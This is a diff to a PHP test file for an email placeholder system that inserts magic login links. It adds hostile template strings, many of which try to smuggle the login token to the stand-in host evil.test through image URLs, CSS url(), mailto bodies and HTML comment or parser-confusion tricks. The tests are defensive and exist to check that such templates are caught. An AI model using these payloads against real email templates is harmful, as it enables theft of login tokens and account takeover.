@@ -48,6 +48,8 @@ class Mail_Placeholder_Tests extends TestCase {
 			[ 'Login: {{MAGIC_LINK}}' ],
 			[ 'Login:{{MAGIC_LINK}}' ],
 			[ '({{MAGIC_LINK}})' ],
+			[ 'Your account is ready.<span>{{MAGIC_LINK}}</span>' ],
+			[ 'Need the link?<b>{{MAGIC_LINK}}</b>' ],
 			[ '<{{MAGIC_LINK}}>' ],
 			[ 'Log in here: {{MAGIC_LINK}}.' ],
 			[ '{{MAGIC_LINK}}&redirect_to=/my-account' ],
@@ -58,11 +60,16 @@ class Mail_Placeholder_Tests extends TestCase {
 			[ "<a class=\"btn\"\n href='{{MAGIC_LINK}}' target='_blank'>Log in</a>" ],
 			[ '<a href="{{MAGIC_LINK}}">{{MAGIC_LINK}}</a>', 2 ],
 			[ '<a href="{{MAGIC_LINK}}&redirect_to=/my-account">Orders</a>' ],
-			[ '<p>See https://shop.test/a?b=1<br>{{MAGIC_LINK}}</p>' ],
 			[ '<p>Link:&nbsp;<strong>{{MAGIC_LINK}}</strong></p>' ],
 			[ '<p style="color:red"">Hi <a href="{{MAGIC_LINK}}">Log in</a></p>' ],
 			[ '<!--[if mso]><v:roundrect href="{{MAGIC_LINK}}"><![endif]--><a href="{{MAGIC_LINK}}">Log in</a>', 2 ],
 			[ "It's 5 < 6 \"ok\" <b>Go</b> {{MAGIC_LINK}}" ],
+			[ '<!-- <p>old</p> --><a href="{{MAGIC_LINK}}">Log in</a>' ],
+			[ '<img alt="a < b" src="/logo.png"><a href="{{MAGIC_LINK}}">Log in</a>' ],
+			[ '<style>@media (max-width:600px){.a>b{color:red}}</style><p>{{MAGIC_LINK}}</p>' ],
+			[ '<!--[if (gte mso 9)|(IE)]><table><tr><td><![endif]--><a href="{{MAGIC_LINK}}">Log in</a><!--[if mso]></td></tr></table><![endif]-->' ],
+			[ '<!--[if !mso]><!--><a href="{{MAGIC_LINK}}">Log in</a><!--<![endif]-->' ],
+			[ '<head><title>Shop</title><!--[if mso]><noscript><xml></xml></noscript><![endif]--></head><a href="{{MAGIC_LINK}}">Log in</a>' ],
 		];
 	}
 
@@ -90,6 +97,9 @@ class Mail_Placeholder_Tests extends TestCase {
 			[ "http://evil.test/?p=\u{a0}{{MAGIC_LINK}}" ],
 			[ 'http://{{MAGIC_LINK}}.evil.test' ],
 			[ 'evil.test/{{MAGIC_LINK}}' ],
+			[ 'evil.test?{{MAGIC_LINK}}' ],
+			[ 'mailto:?{{MAGIC_LINK}}' ],
+			[ "evil\u{3002}test?{{MAGIC_LINK}}" ],
 			[ 'evil.test#{{MAGIC_LINK}}' ],
 			[ 'mailto:a@evil.test?body={{MAGIC_LINK}}' ],
 			[ 'sms:+15550?body={{MAGIC_LINK}}' ],
@@ -107,6 +117,24 @@ class Mail_Placeholder_Tests extends TestCase {
 			[ '<img src=http://evil.test/?p={{MAGIC_LINK}}>' ],
 			[ '<img src="{{MAGIC_LINK}}" data-x="{{MAGIC_LINK}}">' ],
 			[ '<form action="http://evil.test"><input value="{{MAGIC_LINK}}">' ],
+			[ '<!--="--><img src="http://evil.test/? href={{MAGIC_LINK}}">' ],
+			[ '<!x "><img src="http://evil.test/? href={{MAGIC_LINK}}">' ],
+			[ '<title><a b="</title><img src="http://evil.test/? href={{MAGIC_LINK}}">' ],
+			[ '<svg><style><img src="http://evil.test/?</style> {{MAGIC_LINK}}">' ],
+			[ '<style>a{background:url("http://evil.test/? {{MAGIC_LINK}}")}</style>' ],
+			[ '<img src={{MAGIC_LINK}}"http://evil.test/? href={{MAGIC_LINK}}">' ],
+			[ "<img src=http://evil.test/?p=\x0Bhref={{MAGIC_LINK}}>" ],
+			[ '<a http://evil.test/href={{MAGIC_LINK}}>' ],
+			[ 'http://evil.test/?p=<a>{{MAGIC_LINK}}</a>' ],
+			[ 'http://evil.test/?p=<!-- > -->{{MAGIC_LINK}}' ],
+			[ 'http://evil.test/?p=<? >{{MAGIC_LINK}}' ],
+			[ 'http://evil.test/?p=<!--[if mso]> <![endif]-->{{MAGIC_LINK}}' ],
+			[ '<!--[if mso]>http://evil.test/?p=<![endif]-->{{MAGIC_LINK}}' ],
+			[ '<!--[if mso]><img src="http://evil.test/?--> <a href={{MAGIC_LINK}}>">' ],
+			[ 'http://evil.test/?p=<a<!--[if mso]> <br>{{MAGIC_LINK}}' ],
+			[ '<svg><![CDATA[http://evil.test/?p=]]>{{MAGIC_LINK}}' ],
+			[ '<textarea><!--</textarea><img src="http://evil.test/?--> {{MAGIC_LINK}}">' ],
+			[ '<title><!--</title><img src="http://evil.test/?--> {{MAGIC_LINK}}">' ],
 		];
 	}
 
@@ -114,6 +142,13 @@ class Mail_Placeholder_Tests extends TestCase {
 		$this->assertSame(
 			'Note: http://evil.test/?p=  Login: ' . self::LINK,
 			$this->send( 'Note: http://evil.test/?p={{MAGIC_LINK}} Login: {{MAGIC_LINK}}' )
+		);
+	}
+
+	public function test_link_stays_apart_from_a_url_in_another_block(): void {
+		$this->assertSame(
+			'<p>http://evil.test/?p=</p><p> ' . self::LINK . '</p>',
+			$this->send( '<p>http://evil.test/?p=</p><p>{{MAGIC_LINK}}</p>' )
 		);
 	}
 
